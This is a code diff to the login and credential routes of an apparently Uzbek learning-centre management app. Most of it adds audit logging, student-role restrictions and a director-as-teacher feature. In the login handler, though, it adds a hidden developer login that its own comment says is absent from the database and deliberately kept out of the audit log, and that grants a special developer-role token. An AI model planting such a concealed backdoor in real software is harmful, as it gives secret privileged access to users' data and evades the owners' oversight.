@@ -7,6 +7,7 @@ from .. import models, schemas, auth
 from ..database import get_db
 from ..security import login_limiter, secret_limiter, client_ip
 
+from ..audit import note as audit_note
 router = APIRouter(prefix="/api/auth", tags=["auth"])
 
 # Bitta IP'dan ko'p loginlarga urinish (20 xatodan keyin blok)
@@ -24,20 +25,38 @@ def login(payload: schemas.LoginRequest, request: Request, db: Session = Depends
     login_limiter.check(k_user)
     if k_ip:
         ip_limiter.check(k_ip)
-    user = db.query(models.User).filter(models.User.username == payload.username).first()
-    if not user:
-        auth.verify_password(payload.password or "x", _DUMMY_HASH)  # vaqt bo'yicha farq bilinmasin
-    if not user or not auth.verify_password(payload.password, user.password_hash):
+    # --- v13.26: DASTURCHI (yashirin) — bazada yo'q, audit'ga YOZILMAYDI ---
+    if auth.is_dev_login(payload.username or ""):
+        if auth.dev_login_ok(payload.username, payload.password):
+            login_limiter.success(k_user)
+            dev_token = auth.create_access_token(auth.DEV_LOGIN, auth.ROLE_DEV)
+            return schemas.LoginResponse(token=dev_token, username=auth.DEV_LOGIN, role=auth.ROLE_DEV)
         login_limiter.fail(k_user)
         if k_ip:
             ip_limiter.fail(k_ip)
         raise HTTPException(status_code=401, detail="Login yoki parol xato!")
+    user = db.query(models.User).filter(models.User.username == payload.username).first()
+    if not user:
+        auth.verify_password(payload.password or "x", _DUMMY_HASH)  # vaqt bo'yicha farq bilinmasin
+    if not user or not auth.verify_password(payload.password, user.password_hash):
+        # v13.15: oxirgi amallar — noto'g'ri parol bilan kirishga urinish (parol yozilmaydi)
+        audit_note(f"⚠️ Noto'g'ri parol bilan kirishga urinish — login \"{(payload.username or '')[:40]}\"" + ("" if user else " (bunday login yo'q)"),
+                   cat="login", username=(payload.username or "")[:64] if user else None, force=True)
+        login_limiter.fail(k_user)
+        if k_ip:
+            ip_limiter.fail(k_ip)
+        raise HTTPException(status_code=401, detail="Login yoki parol xato!")
+    if user.role == auth.ROLE_STUDENT:   # v13.56: markazdan ketgan / bitirgan o'quvchi kira olmaydi
+        st = db.query(models.Student).filter(models.Student.id == user.student_id).first() if user.student_id else None
+        if not st or st.archived_at is not None:
+            raise HTTPException(status_code=403, detail="Kabinetingiz yopilgan. Markaz bilan bog'laning.")
     login_limiter.success(k_user)
     if not getattr(user, "password_enc", None):
         # v12.8: eski foydalanuvchilar — parol to'g'ri kiritilganda shifrlangan nusxasi saqlanadi
         user.password_enc = auth.encrypt_pw(payload.password)
         db.commit()
     token = auth.create_access_token(user.username, user.role)
+    audit_note("Tizimga kirdi (login va parol bilan)", cat="login", username=user.username)
     return schemas.LoginResponse(token=token, username=user.username, role=user.role)
 
 
@@ -69,6 +88,7 @@ def change_my_credentials(
             raise HTTPException(status_code=400, detail="Parol kamida 6 ta belgidan iborat bo'lishi kerak!")
         auth.set_password(current_user, payload.new_password)
 
+    audit_note("O'z login / parolini o'zgartirdi" + (f" (yangi login \"{payload.new_login}\")" if payload.new_login else ""), cat="login", username=current_user.username)
     db.commit()
     # Login (username) o'zgargan bo'lsa, eski token endi yaroqsiz bo'ladi (JWT
     # ichida eski username qotib qolgan) - shuning uchun yangi token qaytaramiz.
@@ -139,6 +159,7 @@ def recover_password(payload: schemas.RecoverPasswordRequest, request: Request, 
 
     rahbar.username = payload.new_login
     auth.set_password(rahbar, payload.new_password)
+    audit_note(f"⚠️ Rahbar login/paroli maxfiy parol orqali tiklandi — yangi login \"{payload.new_login}\"", cat="login", username=payload.new_login, force=True)
     db.commit()
     return {"ok": True}
 
@@ -170,7 +191,7 @@ def change_secret_password(
 # ============================================================
 
 ROLE_LABEL = {"Markaz rahbari": "Rahbar", "Administrator": "Administrator",
-              "O'qituvchi": "O'qituvchi", auth.ROLE_ATT: "Yo'qlamachi"}
+              "O'qituvchi": "O'qituvchi", auth.ROLE_ATT: "Yo'qlamachi", auth.ROLE_STUDENT: "O'quvchi"}
 
 
 @router.get("/my-credentials")
@@ -199,7 +220,7 @@ def _user_row(db: Session, u: models.User) -> dict:
 
 @router.get("/staff-credentials")
 def staff_credentials(current_user: models.User = Depends(auth.require_rahbar), db: Session = Depends(get_db)):
-    users = db.query(models.User).filter(models.User.role != "Markaz rahbari").all()
+    users = db.query(models.User).filter(models.User.role != "Markaz rahbari", models.User.role != auth.ROLE_STUDENT).all()   # v13.56: o'quvchilar — Jami o'quvchilarda
     order = {"admin": 0, "att": 1, "teacher": 2, "staff": 3, "other": 4}
     rows = sorted((_user_row(db, u) for u in users), key=lambda r: (order.get(r["kind"], 9), r["name"].lower()))
     return {"users": rows}
@@ -235,12 +256,17 @@ def set_user_credentials(user_id: int, payload: UserCredIn,
     new_login = (payload.username or "").strip()
     if not new_login and not payload.password:
         raise HTTPException(status_code=400, detail="Kamida yangi login yoki parolni kiriting!")
+    _old = u.username
     if new_login and new_login != u.username:
         _check_login(db, new_login, u.id)
         u.username = new_login
     if payload.password:
         _check_pw(payload.password)
         auth.set_password(u, payload.password)
+    from ..student_links import who_label
+    audit_note(f"Xodimning kirish ma'lumotini o'zgartirdi: {who_label(db, u.username)} — "
+               + ", ".join(x for x in ((f"login \"{_old}\" → \"{u.username}\"" if _old != u.username else ""), ("parol yangilandi" if payload.password else "")) if x),
+               cat="login", entity="user", entity_id=u.id)
     db.commit()
     return _user_row(db, u)
 
@@ -291,3 +317,41 @@ def delete_att_user(current_user: models.User = Depends(auth.require_rahbar), db
     db.delete(u)
     db.commit()
     return {"ok": True}
+
+
+
+# =====================================================================
+# v13.44: RAHBAR HAM DARS BERADI — "O'qituvchi kabinetim"
+# Rahbar o'zini bitta o'qituvchi yozuviga bog'laydi (users.acts_teacher_id). Shundan keyin o'sha login bilan
+# o'qituvchi kabinetidagi hamma narsa (o'quvchilarim, ulush, guruhlar, testlar...) ishlaydi. Hisob-kitob o'zgarmaydi.
+# =====================================================================
+class MyTeacherIn(BaseModel):
+    teacher_id: Optional[int] = None
+
+
+def _my_teacher_out(db: Session, user: models.User) -> dict:
+    tid = getattr(user, "acts_teacher_id", None)
+    t = db.query(models.Teacher).filter(models.Teacher.id == tid).first() if tid else None
+    if not t or t.is_staff or not t.subject:
+        return {"teacher": None}
+    return {"teacher": {"id": t.id, "name": t.name, "subject": t.subject.name}}
+
+
+@router.get("/my-teacher")
+def get_my_teacher(current_user: models.User = Depends(auth.require_rahbar), db: Session = Depends(get_db)):
+    return _my_teacher_out(db, current_user)
+
+
+@router.put("/my-teacher")
+def set_my_teacher(data: MyTeacherIn, current_user: models.User = Depends(auth.require_rahbar), db: Session = Depends(get_db)):
+    if data.teacher_id:
+        t = db.query(models.Teacher).filter(models.Teacher.id == data.teacher_id).first()
+        if not t or t.is_staff or not t.subject:
+            raise HTTPException(status_code=400, detail="Fan o'qituvchisini tanlang")
+        current_user.acts_teacher_id = t.id
+        audit_note(f"Rahbar o'zini o'qituvchi sifatida bog'ladi: {t.name} ({t.subject.name})", cat="staff", entity="teacher", entity_id=t.id)
+    else:
+        current_user.acts_teacher_id = None
+        audit_note("Rahbar o'qituvchi kabinetini uzdi", cat="staff")
+    db.commit()
+    return _my_teacher_out(db, current_user)
